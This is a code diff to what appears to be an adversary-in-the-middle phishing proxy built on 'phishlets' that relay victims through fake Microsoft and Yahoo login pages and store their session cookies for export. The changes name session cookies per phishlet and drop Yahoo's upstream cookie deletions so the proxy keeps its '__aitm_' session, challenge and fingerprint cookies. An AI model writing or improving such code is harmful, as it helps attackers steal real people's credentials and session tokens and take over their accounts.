@@ -122,6 +122,14 @@ function parseCookies(h) {
   return String(h || '').split(';').map((s) => s.trim()).filter(Boolean);
 }
 
+// A Set-Cookie belongs to the proxy's own `__aitm_` namespace (session id,
+// challenge/fingerprint cookies) rather than the upstream IdP. Upstream may
+// emit a spurious `name=DELETE` for it (Yahoo deletes unknown cookies); the
+// proxy must keep its own, so those upstream set-cookies are dropped.
+function isOwnCookie(setCookie) {
+  return /^__aitm_/.test(String(setCookie).split('=')[0].trim());
+}
+
 // Is this a top-level document load (or a frame), i.e. something a human
 // "navigates" to? Subresources (script/style/image/font/xhr) are not: they are
 // consequences of a page that already passed the gates.
@@ -532,8 +540,10 @@ class ProxyServer {
 
     // Session identity: a cookie the browser carries across every phish
     // subdomain, so one human = one jar even though they bounce through
-    // login -> aadcdn -> login again.
-    const sessionId = this.sessionFrom(req, res, host);
+    // login -> aadcdn -> login again. The name is per-phishlet: a visitor who
+    // returns and signs into a DIFFERENT phishlet must not inherit the previous
+    // phishlet's session row (which is labelled with its first phishlet/host).
+    const sessionId = this.sessionFrom(req, res, host, phishlet);
     record.sessionId = sessionId;
     record.phishlet = phishlet.name;
     const jar = this.jars.get(sessionId);
@@ -883,11 +893,18 @@ class ProxyServer {
   }
 
   // Reuse an inbound session cookie if present, otherwise mint one and set it
-  // on the way out. The cookie is host-scoped to the base domain so every
-  // phish subdomain shares the jar.
-  sessionFrom(req, res, host) {
+  // on the way out. The cookie is host-scoped to the base domain so every phish
+  // subdomain shares the jar, and NAME-scoped to the phishlet so switching
+  // phishlet starts a fresh session instead of extending an old one.
+  sessionCookieName(phishlet) {
+    const n = phishlet && phishlet.name ? String(phishlet.name).replace(/[^A-Za-z0-9_-]/g, '') : '';
+    return n ? `${this.sessionCookie}_${n}` : this.sessionCookie;
+  }
+
+  sessionFrom(req, res, host, phishlet) {
+    const name = this.sessionCookieName(phishlet);
     const existing = parseCookieHeader(req.headers.cookie || '')
-      .find((c) => c.name === this.sessionCookie);
+      .find((c) => c.name === name);
     if (existing && existing.value && /^[A-Za-z0-9_-]{16,64}$/.test(existing.value)) {
       return existing.value;
     }
@@ -897,17 +914,18 @@ class ProxyServer {
     // id, burying the real login under `fonts.`/`aadcdn.` rows. Reuse a recent id
     // for the same client (ip+ua) so a single visit stays one session. The window
     // is generous (2 min) because a slow, multi-host page load can span tens of
-    // seconds; `at` refreshes on every reuse.
-    const clientKey = `${this.clientIp(req)}|${req.headers['user-agent'] || ''}`;
+    // seconds; `at` refreshes on every reuse. The key includes the cookie name so
+    // two phishlets hit by the same client do not collapse into one session.
+    const clientKey = `${this.clientIp(req)}|${req.headers['user-agent'] || ''}|${name}`;
     const recent = this.recentByClient.get(clientKey);
     if (recent && Date.now() - recent.at < 120000) {
-      this.attachSessionCookie(res, host, recent.id);
+      this.attachSessionCookie(res, host, recent.id, phishlet);
       recent.at = Date.now();
       return recent.id;
     }
 
     const id = crypto.randomBytes(18).toString('base64url');
-    this.attachSessionCookie(res, host, id);
+    this.attachSessionCookie(res, host, id, phishlet);
     this.recentByClient.set(clientKey, { id, at: Date.now() });
     if (this.recentByClient.size > 500) {
       const cut = Date.now() - 300000;
@@ -916,10 +934,10 @@ class ProxyServer {
     return id;
   }
 
-  attachSessionCookie(res, host, id) {
-    const phishlet = this.phishletForHost(host);
+  attachSessionCookie(res, host, id, phishletArg) {
+    const phishlet = phishletArg || this.phishletForHost(host);
     const domain = phishlet ? phishlet.baseDomain : stripPort(host);
-    const cookie = `${this.sessionCookie}=${id}; Path=/; Secure; HttpOnly; SameSite=Lax` +
+    const cookie = `${this.sessionCookieName(phishlet)}=${id}; Path=/; Secure; HttpOnly; SameSite=Lax` +
       (domain ? `; Domain=${domain}` : '');
     const prior = res.getHeader('set-cookie');
     if (!prior) res.setHeader('set-cookie', [cookie]);
@@ -1334,7 +1352,14 @@ class ProxyServer {
     // without storing loses the export, storing without rewriting loses the
     // login on the second hop.
     if (headers['set-cookie']) {
-      const values = Array.isArray(headers['set-cookie']) ? headers['set-cookie'] : [headers['set-cookie']];
+      // Upstream `login.yahoo.com` deletes every cookie it does not recognise
+      // by echoing `name=DELETE; Max-Age=0`. Our `__aitm_*` cookies ride along
+      // on the request, so upstream "deletes" them - and after the domain
+      // rewrite that delete lands on OUR base domain and wipes the session/
+      // challenge/fingerprint cookies. Drop upstream set-cookies for the
+      // `__aitm_` namespace; we own them.
+      const values = (Array.isArray(headers['set-cookie']) ? headers['set-cookie'] : [headers['set-cookie']])
+        .filter((v) => !isOwnCookie(v));
       const stored = values.map((v) => ctx.jar.store(v, {
         baseDomain: phishlet.baseDomain,
         phishHost: host,
@@ -1618,5 +1643,6 @@ module.exports = {
   parseCookies,
   isNavigationRequest,
   DEFAULT_USER_AGENT,
-  addSelfToCsp
+  addSelfToCsp,
+  isOwnCookie
 };
